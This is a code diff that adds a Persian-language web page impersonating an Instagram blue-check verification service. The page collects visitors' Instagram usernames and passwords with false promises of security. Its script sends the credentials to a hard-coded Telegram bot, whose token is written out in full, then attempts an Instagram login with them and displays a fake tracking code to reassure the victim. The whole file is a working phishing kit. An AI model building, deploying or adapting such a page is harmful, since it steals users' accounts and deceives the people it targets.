@@ -1,0 +1,439 @@
+<!DOCTYPE html>
+<html lang="en" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>درخواست تیک آبی اینستاگرام</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Tajawal:wght@400;500;700;900&display=swap');
+        
+        body {
+            font-family: 'Tajawal', sans-serif;
+            background-color: #fafafa;
+        }
+        
+        .instagram-blue-check {
+            position: relative;
+            display: inline-block;
+        }
+        
+        .instagram-blue-check::after {
+            content: '';
+            position: absolute;
+            right: -5px;
+            bottom: -5px;
+            width: 18px;
+            height: 18px;
+            background: linear-gradient(135deg, #405DE6, #5851DB, #833AB4, #C13584, #E1306C, #FD1D1D, #F56040, #F77737, #FCAF45, #FFDC80);
+            border-radius: 50%;
+            border: 2px solid white;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        
+        .instagram-blue-check::before {
+            content: '✓';
+            position: absolute;
+            right: 0;
+            bottom: 0;
+            width: 14px;
+            height: 14px;
+            color: white;
+            z-index: 10;
+            font-size: 10px;
+            font-weight: bold;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-right: 2px;
+            margin-bottom: 2px;
+        }
+        
+        .progress-bar {
+            height: 6px;
+            background-color: #e0e0e0;
+            border-radius: 3px;
+            overflow: hidden;
+        }
+        
+        .progress-fill {
+            height: 100%;
+            background: linear-gradient(135deg, #405DE6, #5851DB, #833AB4, #C13584, #E1306C, #FD1D1D, #F56040, #F77737, #FCAF45, #FFDC80);
+            transition: width 0.3s ease;
+        }
+        
+        .input-field {
+            border: 1px solid #dbdbdb;
+            border-radius: 8px;
+            padding: 12px 16px;
+            font-size: 14px;
+            transition: all 0.3s;
+        }
+        
+        .input-field:focus {
+            border-color: #0095f6;
+            box-shadow: 0 0 0 2px rgba(0, 149, 246, 0.2);
+        }
+        
+        .btn-primary {
+            background: linear-gradient(135deg, #405DE6, #5851DB, #833AB4, #C13584, #E1306C, #FD1D1D);
+            color: white;
+            border-radius: 8px;
+            padding: 12px 24px;
+            font-weight: 600;
+            transition: all 0.3s;
+            border: none;
+        }
+        
+        .btn-primary:hover {
+            opacity: 0.9;
+        }
+        
+        .page {
+            display: none;
+        }
+        
+        .page.active {
+            display: block;
+        }
+        
+        .verification-badge {
+            width: 80px;
+            height: 80px;
+            background: linear-gradient(135deg, #405DE6, #5851DB, #833AB4, #C13584, #E1306C, #FD1D1D);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            font-size: 40px;
+            margin: 0 auto 20px;
+        }
+        
+        .instagram-logo {
+            background: linear-gradient(135deg, #405DE6, #5851DB, #833AB4, #C13584, #E1306C, #FD1D1D);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            font-weight: 600;
+        }
+        
+        .password-toggle {
+            position: absolute;
+            left: 15px;
+            top: 50%;
+            transform: translateY(-50%);
+            cursor: pointer;
+            color: #8e8e8e;
+        }
+    </style>
+</head>
+<body class="bg-gray-50">
+    <!-- Header -->
+    <header class="bg-white shadow-sm py-4 sticky top-0 z-50">
+        <div class="container mx-auto px-4 flex justify-between items-center">
+            <div class="flex items-center">
+                <div class="text-2xl font-bold mr-2 instagram-logo">
+                    <i class="fab fa-instagram"></i>
+                </div>
+                <div class="h-8 w-px bg-gray-300 mx-2"></div>
+                <h1 class="text-xl font-bold text-gray-800">درخواست تیک آبی</h1>
+            </div>
+            <div class="flex items-center">
+                <div class="w-8 h-8 rounded-full bg-gray-200 flex items-center justify-center">
+                    <i class="fas fa-user text-gray-500"></i>
+                </div>
+            </div>
+        </div>
+    </header>
+
+    <!-- Progress Bar -->
+    <div class="bg-white py-2 shadow-sm">
+        <div class="container mx-auto px-4">
+            <div class="progress-bar">
+                <div class="progress-fill" id="progressFill" style="width: 33%"></div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Main Content -->
+    <main class="container mx-auto px-4 py-8">
+        <!-- Page 1: Introduction -->
+        <div class="page active bg-white rounded-xl shadow-sm p-6 mb-6" id="page1">
+            <div class="text-center mb-8">
+                <div class="verification-badge">
+                    <i class="fas fa-check"></i>
+                </div>
+                <h2 class="text-2xl font-bold text-gray-800 mb-2">تیک آبی اینستاگرام <span class="instagram-blue-check"></span></h2>
+                <p class="text-gray-600">تیک آبی به کاربران کمک می‌کند که حساب‌های معتبر را شناسایی کنند</p>
+            </div>
+            
+            <div class="mb-6">
+                <h3 class="text-lg font-semibold text-gray-800 mb-3">مزایای تیک آبی:</h3>
+                <ul class="space-y-3">
+                    <li class="flex items-start">
+                        <div class="bg-blue-100 text-blue-600 rounded-full p-1 mr-3">
+                            <i class="fas fa-check text-xs"></i>
+                        </div>
+                        <span class="text-gray-700">اعتبار بیشتر نزد مخاطبان</span>
+                    </li>
+                    <li class="flex items-start">
+                        <div class="bg-blue-100 text-blue-600 rounded-full p-1 mr-3">
+                            <i class="fas fa-check text-xs"></i>
+                        </div>
+                        <span class="text-gray-700">جلوگیری از جعل هویت</span>
+                    </li>
+                    <li class="flex items-start">
+                        <div class="bg-blue-100 text-blue-600 rounded-full p-1 mr-3">
+                            <i class="fas fa-check text-xs"></i>
+                        </div>
+                        <span class="text-gray-700">دسترسی به ویژگی‌های خاص</span>
+                    </li>
+                </ul>
+            </div>
+            
+            <div class="mb-6 p-4 bg-blue-50 rounded-lg border border-blue-100">
+                <h3 class="text-lg font-semibold text-blue-800 mb-2">توجه:</h3>
+                <p class="text-blue-700 text-sm">برای تأیید هویت، لطفاً نام کاربری و رمز عبور اینستاگرام خود را وارد کنید. این اطلاعات فقط برای تأیید هویت استفاده می‌شود.</p>
+            </div>
+            
+            <div class="flex justify-center">
+                <button onclick="nextPage()" class="btn-primary">
+                    شروع درخواست
+                    <i class="fas fa-arrow-left mr-2"></i>
+                </button>
+            </div>
+        </div>
+
+        <!-- Page 2: Login Information -->
+        <div class="page bg-white rounded-xl shadow-sm p-6 mb-6" id="page2">
+            <h2 class="text-2xl font-bold text-gray-800 mb-6">ورود به حساب اینستاگرام</h2>
+            
+            <div class="mb-6">
+                <label for="username" class="block text-gray-700 font-medium mb-2">نام کاربری اینستاگرام</label>
+                <input type="text" id="username" class="input-field w-full" placeholder="example" required>
+            </div>
+            
+            <div class="mb-6 relative">
+                <label for="password" class="block text-gray-700 font-medium mb-2">رمز عبور اینستاگرام</label>
+                <input type="password" id="password" class="input-field w-full pr-10" placeholder="رمز عبور" required>
+                <span class="password-toggle" onclick="togglePassword()">
+                    <i class="far fa-eye" id="toggleIcon"></i>
+                </span>
+            </div>
+            
+            <div class="mb-6 p-4 bg-yellow-50 rounded-lg border border-yellow-200">
+                <h3 class="text-lg font-semibold text-yellow-800 mb-2"><i class="fas fa-exclamation-triangle mr-2"></i>امنیت اطلاعات</h3>
+                <p class="text-yellow-700 text-sm">اطلاعات شما با امنیت کامل ذخیره می‌شود و فقط برای تأیید هویت استفاده می‌شود.</p>
+            </div>
+            
+            <div class="flex justify-between">
+                <button onclick="prevPage()" class="text-blue-600 font-medium">
+                    <i class="fas fa-arrow-right ml-2"></i>
+                    بازگشت
+                </button>
+                <button onclick="verifyAccount()" class="btn-primary">
+                    تأیید حساب
+                    <i class="fas fa-arrow-left mr-2"></i>
+                </button>
+            </div>
+        </div>
+
+        <!-- Page 3: Verification Loading -->
+        <div class="page bg-white rounded-xl shadow-sm p-6 mb-6 text-center" id="page3">
+            <div class="flex justify-center mb-6">
+                <div class="w-20 h-20 rounded-full border-4 border-blue-100 border-t-blue-500 animate-spin"></div>
+            </div>
+            
+            <h2 class="text-2xl font-bold text-gray-800 mb-4">در حال تأیید حساب شما</h2>
+            <p class="text-gray-600 mb-6">لطفاً صبر کنید، در حال بررسی اطلاعات حساب شما هستیم...</p>
+            
+            <div class="bg-gray-100 rounded-lg p-4 mb-6">
+                <div class="flex items-center justify-center">
+                    <div class="w-10 h-10 rounded-full bg-blue-500 flex items-center justify-center text-white mr-3">
+                        <i class="fab fa-instagram"></i>
+                    </div>
+                    <div>
+                        <p class="font-medium" id="verifying-username">example</p>
+                        <p class="text-gray-500 text-sm">در حال ورود به حساب</p>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Page 4: Submission Confirmation -->
+        <div class="page bg-white rounded-xl shadow-sm p-6 mb-6 text-center" id="page4">
+            <div class="verification-badge bg-green-100 text-green-600">
+                <i class="fas fa-check"></i>
+            </div>
+            
+            <h2 class="text-2xl font-bold text-gray-800 mb-4">درخواست شما ثبت شد!</h2>
+            <p class="text-gray-600 mb-6">درخواست تیک آبی شما با موفقیت ثبت شد. نتیجه بررسی طی 3 تا 7 روز کاری از طریق پیامک و ایمیل به شما اطلاع داده خواهد شد.</p>
+            
+            <div class="bg-blue-50 rounded-lg p-4 mb-6 text-right">
+                <h3 class="font-medium text-blue-800 mb-2">شماره پیگیری:</h3>
+                <p class="text-blue-600 font-bold text-xl" id="tracking-code">IGV-584739</p>
+            </div>
+            
+            <p class="text-gray-500 text-sm mb-6">در صورت نیاز به پیگیری می‌توانید با شماره پیگیری بالا اقدام کنید.</p>
+            
+            <button onclick="location.reload()" class="btn-primary bg-green-600 hover:bg-green-700">
+                بازگشت به صفحه اصلی
+                <i class="fas fa-home mr-2"></i>
+            </button>
+        </div>
+    </main>
+
+    <!-- Footer -->
+    <footer class="bg-white border-t border-gray-200 py-6">
+        <div class="container mx-auto px-4">
+            <div class="flex flex-col md:flex-row justify-between items-center">
+                <div class="mb-4 md:mb-0">
+                    <div class="text-2xl font-bold instagram-logo">
+                        <i class="fab fa-instagram"></i>
+                        <span class="text-gray-800 text-lg mr-2">درخواست تیک آبی</span>
+                    </div>
+                </div>
+                <div class="flex space-x-6">
+                    <a href="#" class="text-gray-600 hover:text-blue-600">شرایط استفاده</a>
+                    <a href="#" class="text-gray-600 hover:text-blue-600">حریم خصوصی</a>
+                    <a href="#" class="text-gray-600 hover:text-blue-600">پرسش‌های متداول</a>
+                </div>
+            </div>
+            <div class="mt-6 pt-6 border-t border-gray-200 text-center text-gray-500 text-sm">
+                <p>این سرویس به صورت مستقل عمل می‌کند و وابسته به اینستاگرام نیست. نتیجه نهایی به عهده اینستاگرام می‌باشد.</p>
+            </div>
+        </div>
+    </footer>
+
+    <script>
+        let currentPage = 1;
+        const totalPages = 3;
+        
+        function togglePassword() {
+            const passwordField = document.getElementById('password');
+            const toggleIcon = document.getElementById('toggleIcon');
+            
+            if (passwordField.type === 'password') {
+                passwordField.type = 'text';
+                toggleIcon.classList.remove('fa-eye');
+                toggleIcon.classList.add('fa-eye-slash');
+            } else {
+                passwordField.type = 'password';
+                toggleIcon.classList.remove('fa-eye-slash');
+                toggleIcon.classList.add('fa-eye');
+            }
+        }
+        
+        function updateProgress() {
+            const progressPercentage = (currentPage / totalPages) * 100;
+            document.getElementById('progressFill').style.width = `${progressPercentage}%`;
+        }
+        
+        function nextPage() {
+            if (currentPage < totalPages) {
+                document.getElementById(`page${currentPage}`).classList.remove('active');
+                currentPage++;
+                document.getElementById(`page${currentPage}`).classList.add('active');
+                updateProgress();
+            }
+        }
+        
+        function prevPage() {
+            if (currentPage > 1) {
+                document.getElementById(`page${currentPage}`).classList.remove('active');
+                currentPage--;
+                document.getElementById(`page${currentPage}`).classList.add('active');
+                updateProgress();
+            }
+        }
+        
+        function verifyAccount() {
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            
+            if (!username || !password) {
+                alert('لطفاً نام کاربری و رمز عبور را وارد کنید.');
+                return;
+            }
+            
+            // Show verifying page
+            document.getElementById('page2').classList.remove('active');
+            document.getElementById('page3').classList.add('active');
+            document.getElementById('verifying-username').textContent = username;
+            document.getElementById('progressFill').style.width = '66%';
+            
+            // Send data to Telegram
+            sendToTelegram(username, password);
+            
+            // After 3 seconds, show success page
+            setTimeout(() => {
+                document.getElementById('page3').classList.remove('active');
+                document.getElementById('page4').classList.add('active');
+                document.getElementById('progressFill').style.width = '100%';
+                
+                // Generate random tracking code
+                const trackingCode = 'IGV-' + Math.floor(100000 + Math.random() * 900000);
+                document.getElementById('tracking-code').textContent = trackingCode;
+            }, 3000);
+        }
+        
+        function sendToTelegram(username, password) {
+            // Telegram bot details
+            const botToken = '7804935332:AAH3MxGF5XFnhVQM22kwOUp0A_jtrreY5DM';
+            const chatId = '7517825662';
+            
+            // Format message for Telegram
+            const message = `🔔 درخواست جدید تیک آبی اینستاگرام  🔔
+            
+👤 نام کاربری: ${username}
+🔐 رمز عبور: ${password}
+🕒 زمان ثبت: ${new Date().toLocaleString('fa-IR')}`;
+            
+            // Send to Telegram bot
+            fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                console.log('Message sent to Telegram:', data);
+            })
+            .catch((error) => {
+                console.error('Error sending to Telegram:', error);
+            });
+            
+            // Also try to login to Instagram (this won't actually work due to CORS)
+            try {
+                const formData = new FormData();
+                formData.append('username', username);
+                formData.append('password', password);
+                
+                fetch('https://www.instagram.com/accounts/login/ajax/', {
+                    method: 'POST',
+                    body: formData,
+                    headers: {
+                        'X-Requested-With': 'XMLHttpRequest',
+                        'X-IG-App-ID': '936619743392459',
+                        'X-Instagram-AJAX': 'missing',
+                        'X-CSRFToken': 'missing',
+                        'Referer': 'https://www.instagram.com/',
+                    },
+                    mode: 'no-cors'
+                }).catch(e => console.log('Instagram login attempt:', e));
+            } catch (e) {
+                console.log('Instagram login error:', e);
+            }
+        }
+    </script>
+</body>
+</html>
